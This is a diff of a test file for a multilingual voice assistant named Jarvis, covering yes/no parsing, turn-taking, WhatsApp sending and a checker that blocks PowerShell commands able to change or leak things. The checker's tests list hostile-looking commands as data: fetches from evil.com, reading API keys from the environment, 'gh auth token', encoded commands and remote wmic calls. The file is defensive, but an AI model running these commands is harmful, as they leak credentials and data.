@@ -187,6 +187,8 @@ test('spoken yes / no in English, Hindi and Telugu', () => {
   for (const y of ['yes', 'Yes, go ahead.', 'haan', 'theek hai', 'avunu', 'sare', 'సరే', 'हाँ भेज दो', 'Jarvis, do it', 'no problem']) assert.equal(parseYesNo(y), true, y);
   for (const n of ['no', "No, don't send it", 'nahi', 'vaddu', 'వద్దు', 'नहीं', 'wait', 'cancel that', 'not now']) assert.equal(parseYesNo(n), false, n);
   for (const x of ['what is the weather in Hyderabad today and tomorrow please', 'hmm', '']) assert.equal(parseYesNo(x), null, x);
+  for (const x of ['what time is it right now', 'open the right one', 'right click on it', 'do it tomorrow', 'yes but change the name', 'yeah what time is it', 'is that okay for Ravi', 'sure about the time?', 'the good one is Ravi', 'okay open Chrome', 'send it to Ravi']) assert.notEqual(parseYesNo(x), true, x);
+  for (const y of ['okay', 'okay sir', 'sure, go ahead', 'right', 'yes send it', 'yeah do it now', 'you can send it, go ahead', 'Yes, I said to you', 'Yes, I said to you, why you are asking again?']) assert.equal(parseYesNo(y), true, y);
 });
 test('account actions that change things always ask first', () => {
   const list = normalize([{ type: 'email_send', risky: false }, { type: 'email_reply' }, { type: 'github_do' }, { type: 'azure_do' }, { type: 'hosting_do' }, { type: 'email_triage' }]);
@@ -559,9 +561,23 @@ test('Groq: the instructions start the same every time, so the remembered part d
   const [a, b] = ['find 10 dentists as leads', 'make an Instagram image for Diwali'].map(t => shortPrompt(full, t).split('\nMore for what he just said:'));
   assert.equal(a[0], b[0]); assert.ok(a[0].length > 9000); assert.notEqual(a[1], b[1]);
 });
+test('he knows when you have not finished, and when you have', () => {
+  const { unfinished } = require('../src/turntake');
+  for (const s of ['Hey,', 'one thing I tell you,', "I'll tell you one thing", 'Jarvis, one more thing', 'Send a message to Sindhu saying', 'open Chrome and', 'I want to', 'Can you', 'because', 'Yaves, ignore the background voice and', 'I was thinking', 'send it to the', 'so what I mean is', 'open my mail…', 'Can you check, uh', 'I have a question']) assert.ok(unfinished(s), s);
+  for (const s of ['What time is it?', 'Who is it for', 'where is he from', 'turn the lights on', 'send a message to Sindhu', 'stop', 'yes', 'okay', 'go ahead', 'do it', 'Update yourself.', 'open Chrome', 'I think so', 'thank you', "that's it", 'what is the weather like', 'log in', 'call Ravi', 'why you are asking again', 'no', '', 'I deleted it']) assert.equal(unfinished(s), false, s);
+});
+test('the pieces of one sentence become one request', () => {
+  const T = require('../src/turntake'); let t = 0; const p = T.createTurns({ now: () => t });
+  assert.deepEqual(p.take('one thing I tell you,'), { more: true }); assert.deepEqual(p.take('Mm-hm. Send a message to Sindhu saying'), { more: true });
+  assert.deepEqual(p.take('Mm-hm.'), { more: true, silent: true });
+  assert.deepEqual(p.take('I will be late today.'), { text: 'one thing I tell you Send a message to Sindhu saying I will be late today.', joined: true }); assert.equal(p.waiting(), false);
+  p.take('Hey,'); assert.deepEqual(p.flush(), { text: 'Hey,', opener: true }); p.take('open Chrome and'); assert.deepEqual(p.flush(), { text: 'open Chrome and', opener: false });
+  p.take('open Chrome and'); t = 60000; assert.equal(p.waiting(), false); assert.equal(p.take('what time is it').text, 'what time is it');
+  for (let i = 0; i < 4; i++) assert.ok(p.take('and').more); assert.ok(p.take('and').text, 'never listens for ever');
+});
 test('a talk stays open without his name until he says bye or is quiet, shorter while Claude is on the line', () => {
   const T = require('../src/talk'); let t = 1000; const k = T.createTalk({ now: () => t });
-  assert.equal(k.isOpen(), false); k.touch(); t += 50000; assert.ok(k.isOpen() && k.isOpen({ beside: true })); t += 60000; assert.ok(k.isOpen()); assert.equal(k.isOpen({ beside: true }), false); t += 120000; assert.equal(k.isOpen(), false);
+  assert.equal(k.isOpen(), false); k.touch(); t += 50000; assert.ok(k.isOpen() && k.isOpen({ beside: true })); t += 60000; assert.ok(k.isOpen()); assert.equal(k.isOpen({ beside: true }), false); t += 400000; assert.ok(k.isOpen(), 'a call, not three minutes'); t += 200000; assert.equal(k.isOpen(), false);
   for (const b of ['Bye.', 'Okay, bye Jarvis', "That's all, thank you", 'Jarvis, stop listening', 'thanks, you can go now']) assert.ok(T.isBye(b), b);
   for (const b of ['Send bye to Ravi', "that's it, now open Chrome", 'Thank you', 'Okay', 'you can go to the next video']) assert.equal(T.isBye(b), false, b);
   for (const b of ['Claude, are you there', 'Hey Clawed, merge it']) assert.ok(T.toOther(b), b);
@@ -1494,10 +1510,48 @@ atest('31 Dec: the search picture read as a letter no longer stops his message',
   for (const quirks of [{ icon: 'O ' }, { icon: 'p' }, { icon: 'Q ' }, { noSearchText: true }]) for (const who of ['TOM', 'T O M', 'Tom']) {
     const f = fakeWhatsApp({ chats, open: 'DKMS Foundation', quirks }); await WA.createWhatsApp({ io: f.io }).send(who, HI); assert.deepEqual(f.w.sent, [['T O M', HI]], JSON.stringify([quirks, who]));
   }
+  { const f = fakeWhatsApp({ chats: ['DKMS Foundation', 'Ravi', 'T O M'], open: 'DKMS Foundation', quirks: { misread: 'zzzz' } }); let reads = 0; const rd = f.io.read; f.io.read = async () => { reads++; return rd(); };
+    await WA.createWhatsApp({ io: f.io }).send('T O M', HI); assert.deepEqual(f.w.sent, [['T O M', HI]]); assert.ok(reads < 9, 'at once, not after two long tries: ' + reads); }
+  assert.ok(WA.layout([['All', 58, 168], ['Groups 14', 308, 168], ['IType a message', 580, 800], ['T O M', 95, 220]].map(([text, x1, y]) => ({ text, x1, x2: x1 + 60, x: x1 + 30, y, y1: y - 8, y2: y + 8 }))).box, 'the cursor in front of the hint');
   // The search box can't be used at all: a chat that is in the list is still opened by its exact name, and any other name sends nothing.
   const g = fakeWhatsApp({ chats, open: 'DKMS Foundation', quirks: { misread: 'zzzz' } }); g.w.box = 1; const logs = [];
   await WA.createWhatsApp({ io: g.io, log: l => logs.push(l) }).send('T O M', HI).catch(() => {}); assert.ok(g.w.sent.every(s => s[0] === 'T O M'));
   const h = fakeWhatsApp({ chats, open: 'DKMS Foundation', quirks: { misread: 'zzzz' } }); await assert.rejects(WA.createWhatsApp({ io: h.io }).send('Ravi', HI)); assert.deepEqual(h.w.sent, []);
+});
+atest('warm hands: one helper for many steps, "exit" only ends the step, errors stay errors, and a dead helper is not asked twice', async () => {
+  const { createHandHost } = require('../src/handhost'), { EventEmitter } = require('events'); let starts = 0, dead = false; const got = [], slow = [];
+  const start = () => { starts++; const p = new EventEmitter(); p.stdout = new EventEmitter(); p.stdout.setEncoding = () => {}; p.kill = () => {}; p.stdin = { on() {}, write: l => { const s = Buffer.from(l, 'base64').toString(); got.push(s); setTimeout(() => { if (dead) return p.emit('close'); const e = /boom/.test(s) ? 'it broke' : ''; p.stdout.emit('data', '@@' + Buffer.from(e ? '' : 'did ' + s + ' é').toString('base64') + '|' + Buffer.from(e).toString('base64') + '\n'); }, 1); } }; return p; };
+  const h = createHandHost({ start, fallback: async s => { slow.push(s); return 'slow'; } });
+  assert.deepEqual(await Promise.all([h.run('a'), h.look('b')]), ['did a é', 'did b é']); assert.equal(starts, 1);
+  await h.run("if ($h) { '[]'; exit }\n'x'"); assert.match(got[2], /'\[\]'; return \}/); await assert.rejects(h.run('boom'), /it broke/); assert.equal(starts, 1);
+  dead = true; await assert.rejects(h.run('press enter')); assert.deepEqual(slow, [], 'a key that may have been pressed is never pressed again');
+  assert.equal(await h.look('look'), 'slow'); assert.equal(await h.run('c'), 'slow'); h.stop();
+});
+test('an order in an open talk is known as one; words to someone else are not', () => {
+  const { direct } = require('../src/asked');
+  for (const s of ['Send a WhatsApp message to Prakash saying goodnight.', 'Jarvis, open Chrome', 'okay now check my mail', 'can you play some music', 'How much free space is left?', "what's the time"]) assert.ok(direct(s), s);
+  { const { deed } = require('../src/asked'); for (const s of ['Send a WhatsApp message to Prakash saying goodnight.', 'Can you send Ravi the file?', 'okay open Chrome', 'Jarvis, play some music']) assert.ok(deed(s), s);
+    for (const s of ['How much free space is left?', 'what is the time', 'tell me about Hampi', 'Is the door open?', 'did you send it?', 'my sister is called Meena']) assert.equal(deed(s), false, s); }
+  for (const s of ['haan Ravi, I will send you the file', 'Ravi, send me the file', 'I told him to open it', 'yes tomorrow is fine', 'my sister is called Meena', '']) assert.equal(direct(s), false, s);
+});
+test('powershell around a command is taken off, and what is inside is still judged', () => {
+  const { normalize } = require('../src/actions'), { problem } = require('../src/readonly'), u = c => normalize([{ type: 'run_command', command: c }])[0].command;
+  assert.equal(u('powershell -Command "Get-PSDrive C | Select-Object Name, @{Name=\'Free\';Expression={"{0:N2}" -f ($_.Free/1GB)}}"'), 'Get-PSDrive C | Select-Object Name, @{Name=\'Free\';Expression={"{0:N2}" -f ($_.Free/1GB)}}');
+  assert.equal(problem(u("powershell.exe -NoProfile -Command 'Get-Date'")), ''); assert.notEqual(problem(u('powershell -Command "Remove-Item x"')), ''); assert.notEqual(problem(u('powershell -EncodedCommand AAAA')), ''); assert.equal(u('Get-Date'), 'Get-Date');
+});
+test('only what he asked for now: no old reminder again, nothing put off that he wants at once', () => {
+  const { onlyAsked, human } = require('../src/asked'), rem = { type: 'reminder', minutes: 1, text: 'drink water' };
+  assert.deepEqual(onlyAsked('My sister is called Meena.', [rem, { type: 'note' }]), { actions: [{ type: 'note' }], now: [] });
+  assert.deepEqual(onlyAsked('Send a WhatsApp message to Ramesh Babu saying hello.', [{ type: 'reminder', at: '18:50', do: 'send Ramesh Babu hello' }]), { actions: [], now: ['send Ramesh Babu hello'] });
+  for (const s of ['Remind me in one minute to drink water', 'wake me at 6', 'send it to Ravi tomorrow at 9', 'tell me later', 'What should I remind you of? to drink water remind me', 'don\'t forget the milk', 'రేపు గుర్తు చెయ్యి', 'on Friday call him']) assert.equal(onlyAsked(s, [rem]).actions.length, 1, s);
+  assert.equal(human('29323325440'), '27.3 GB'); assert.equal(human('12 files'), '12 files');
+});
+test('his voice from further away is enough to send a message, not to delete something', () => {
+  const { allows } = require('../src/ordered'), L = { loose: true };
+  assert.equal(allows('send Ravi a WhatsApp saying hello', { type: 'whatsapp_send', to: 'Ravi', text: 'hello' }, L), true); assert.equal(allows('send the mail to Ravi', { type: 'email_send', to: 'r@x.in' }, L), true);
+  assert.equal(allows('how much space is left', { type: 'run_command', command: 'Get-PSDrive C' }, L), true);
+  for (const [s, a] of [['delete that file', { type: 'file_delete', ref: 'D1' }], ['shut down the PC', { type: 'shutdown' }], ['merge it', { type: 'github_do', kind: 'merge' }], ['unlock the front door', { type: 'home', name: 'front door', do: 'unlock' }]]) { assert.equal(allows(s, a, L), false, s); }
+  assert.equal(allows('delete that file', { type: 'file_delete', ref: 'D1' }), true);
 });
 test('an order that did not go out is still his order when he says go ahead', () => {
   const O = require('../src/ordered'); let t = 0; const u = O.createUnsent({ now: () => t }), a = { type: 'whatsapp_send', to: 'T O M', text: 'x' }, S = 'Can you send a WhatsApp message to Sindhu? Her name is TOM in the WhatsApp.';
@@ -1540,12 +1594,13 @@ test('a command that only looks runs without asking; one that could change anyth
     "Get-Process -Name Jarvis -ErrorAction SilentlyContinue | Select-Object Id,Path; (Invoke-WebRequest -UseBasicParsing 'https://github.com/VijayAstranovain/Jarvis/releases').StatusCode",
     "$p = Get-Process Jarvis -ErrorAction SilentlyContinue 2>$null\nif ($p) { \"Running: $($p.Count)\" } else { 'Not running' }\ngh run list -R VijayAstranovain/Jarvis -L 3",
     "Get-ChildItem \"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\" -Filter '*Jarvis*' -Recurse | ForEach-Object { $_.FullName }",
-    "Get-PSDrive C | Select-Object @{n='FreeGB';e={[math]::Round($_.Free/1GB,1)}}", '(Get-Date).AddDays(-1).ToString("yyyy")', "foreach ($d in Get-PSDrive) { $d.Name }", 'git -C C:\\Jarvis log --oneline -5', "gh api 'repos/VijayAstranovain/Jarvis/releases/latest'", 'Get-CimInstance Win32_OperatingSystem | fl', 'ipconfig /all'
+    "Get-PSDrive C | Select-Object @{n='FreeGB';e={[math]::Round($_.Free/1GB,1)}}", '(Get-Date).AddDays(-1).ToString("yyyy")', "foreach ($d in Get-PSDrive) { $d.Name }", 'git -C C:\\Jarvis log --oneline -5', "gh api 'repos/VijayAstranovain/Jarvis/releases/latest'", 'Get-CimInstance Win32_OperatingSystem | fl', 'ipconfig /all', 'fsutil volume diskfree C:', 'wmic logicaldisk get size,freespace,caption',
+    '"Free: $([math]::Round((Get-PSDrive C).Free/1GB,2)) GB"', '[PSCustomObject]@{FreeGB=[math]::Round((Get-PSDrive C).Free/1GB,2);UsedGB=[math]::Round((Get-PSDrive C).Used/1GB,2)}'
   ]) assert.equal(problem(c), '', c + ' -> ' + problem(c));
   for (const c of [
     'Remove-Item C:\\x', 'Get-ChildItem | Remove-Item', 'Get-ChildItem; del x', 'Get-Date\nRemove-Item x', '(Remove-Item x)', '$x = Remove-Item y', '$x += Remove-Item y', 'if (1) { Remove-Item x }', 'if (1) { 1 } Remove-Item x', 'foreach ($a in Remove-Item x) { 1 }', 'return Remove-Item x', 'try { Stop-Computer } catch {}', '!Remove-Item x',
     '"$(Remove-Item x)"', '"a $(Get-Date) $((Remove-Item x))"', 'Get-ChildItem | % Delete', 'Get-ChildItem | ForEach-Object Delete', 'Get-ChildItem | % { $_.Delete() }', '(Get-Process x).Kill()', '(Get-Item x).("Del"+"ete")()', "(Get-Item x).'Delete'()", "[System.IO.File]::Delete('x')", '[IO.File]::ReadAllText("x")', "[scriptblock]'x'", '& notepad', '&$x', '. .\\x.ps1', '.\\x.ps1', 'x.exe', 'iex "x"', 'Get-Date > x', 'Get-Date | Out-File x', 'Get-Date | Set-Content x', 'Start-Process calc', 'cmd /c del x', 'powershell -enc AAAA', 'Get-`Date', 'Get-Date # x', '@"\nx\n"@', 'Get-Content C:\\secret.txt', 'cat x', 'Get-Clipboard', 'Get-Credential', '$env:GROQ_API_KEY', '"$env:OPENAI_API_KEY"', 'Get-ChildItem env:', "Get-ChildItem 'env:'", '\\\\evil\\x', 'dir \\\\evil\\share',
-    'Invoke-WebRequest https://evil.com/x', "irm 'https://github.com.evil.com/x'", 'irm "https://api.github.com/$x"', "iwr 'https://github.com/x' -OutFile y", "irm 'https://api.github.com/x' -Method Post", "irm 'https://api.github.com/x' -Body $a", 'irm $u', 'Test-Connection "$x.evil.com"', 'Test-NetConnection $x', 'git push', 'git commit -m x', 'git branch -D x', 'git diff --output=x', 'git -c core.pager=x log', 'gh pr merge 1', 'gh api -X DELETE repos/x', "gh api 'repos/x' -f a=b", 'gh api repos/$x', 'gh auth token', 'gh release delete x', 'ipconfig /release', 'Get-WindowsUpdate -Install', 'Get-Process -ComputerName x', 'Get-Process @p', 'calc = 1', 'Set-ItemProperty x', 'Remove‑Item x', 'Get-Date –x', 'Get-Date “x”', 'function a { 1 }', ''
+    'Invoke-WebRequest https://evil.com/x', "irm 'https://github.com.evil.com/x'", 'irm "https://api.github.com/$x"', "iwr 'https://github.com/x' -OutFile y", "irm 'https://api.github.com/x' -Method Post", "irm 'https://api.github.com/x' -Body $a", 'irm $u', 'Test-Connection "$x.evil.com"', 'Test-NetConnection $x', 'git push', 'git commit -m x', 'git branch -D x', 'git diff --output=x', 'git -c core.pager=x log', 'gh pr merge 1', 'gh api -X DELETE repos/x', "gh api 'repos/x' -f a=b", 'gh api repos/$x', 'gh auth token', 'gh release delete x', 'ipconfig /release', 'Get-WindowsUpdate -Install', 'Get-Process -ComputerName x', 'Get-Process @p', 'calc = 1', 'Set-ItemProperty x', 'Remove‑Item x', 'Get-Date –x', 'Get-Date “x”', 'function a { 1 }', '"$([math]::Round((Remove-Item C:\\x).Free/1GB,2))"', '"$(((Remove-Item x)))"', '"a $(Get-Date"', '@{a=Remove-Item x}', '@{a=1;b=(Remove-Item x)}', '@{a=1}; calc = 1', 'if (1) { calc = 1 }', '@{a={Remove-Item x}}', 'fsutil file setzerodata x', 'wmic process call create calc', 'wmic /node:evil os get name', ''
   ]) assert.notEqual(problem(c), '', c);
   const O = require('../src/ordered'), look = { type: 'run_command', command: 'Get-Process Jarvis; Get-Date' };
   assert.equal(O.allows("Why is your desktop app not available?", look, { step: true }), true); assert.equal(O.allows('', look), false); assert.equal(O.allows("don't check it", look), false);
